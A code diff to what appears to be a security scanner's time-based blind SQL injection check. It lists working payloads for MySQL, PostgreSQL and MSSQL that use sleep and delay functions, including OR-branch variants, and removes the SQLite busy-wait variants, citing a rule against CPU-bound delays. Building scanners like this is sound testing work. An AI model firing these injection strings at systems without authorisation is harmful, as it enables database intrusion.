@@ -534,19 +534,17 @@ export async function diffSqlTimeDifferential(ctx: DiffContext, grant: Grant): P
   const delaySec = Number((delayMs / 1000).toFixed(2))
   const delaySecInt = Math.max(1, Math.round(delayMs / 1000))
 
-  const sqliteDelay = Math.min(90_000_000, delayMs * 25_000)
-  const allCandidates: Array<{ dialect: 'mysql' | 'postgres' | 'mssql' | 'sqlite'; style: string; payload: string }> = [
+  // Linear sleep constructs only (C13 timing-dose bans CPU-bound SQLite busy-wait delays).
+  const allCandidates: Array<{ dialect: 'mysql' | 'postgres' | 'mssql'; style: string; payload: string }> = [
     { dialect: 'mysql', style: 'numeric', payload: `${baseValue} AND SLEEP(${delaySec})` },
     { dialect: 'mysql', style: 'single_quote', payload: `${baseValue}' AND SLEEP(${delaySec})-- -` },
     { dialect: 'postgres', style: 'single_quote', payload: `${baseValue}' AND (SELECT 1 FROM pg_sleep(${delaySec})) IS NULL-- -` },
     { dialect: 'postgres', style: 'numeric', payload: `${baseValue} AND (SELECT 1 FROM pg_sleep(${delaySec})) IS NULL` },
     { dialect: 'mssql', style: 'single_quote', payload: `${baseValue}'; WAITFOR DELAY '0:0:${delaySecInt}'-- -` },
-    { dialect: 'sqlite', style: 'single_quote', payload: `${baseValue}' AND 1=LIKE('ABCDEFG',UPPER(HEX(RANDOMBLOB(${sqliteDelay}))))-- -` },
     // OR-branch variants keep the delay expression reachable when the left comparison is false (a
     // blind query often filters on a value the caller's own baseline does not match).
     { dialect: 'mysql', style: 'or_branch', payload: `${baseValue}' OR SLEEP(${delaySec})-- -` },
     { dialect: 'postgres', style: 'or_branch', payload: `${baseValue}' OR (SELECT 1 FROM pg_sleep(${delaySec})) IS NULL-- -` },
-    { dialect: 'sqlite', style: 'or_branch', payload: `${baseValue}' OR 1=LIKE('ABCDEFG',UPPER(HEX(RANDOMBLOB(${sqliteDelay}))))-- -` },
   ]
   const candidates = req.dialect
     ? [
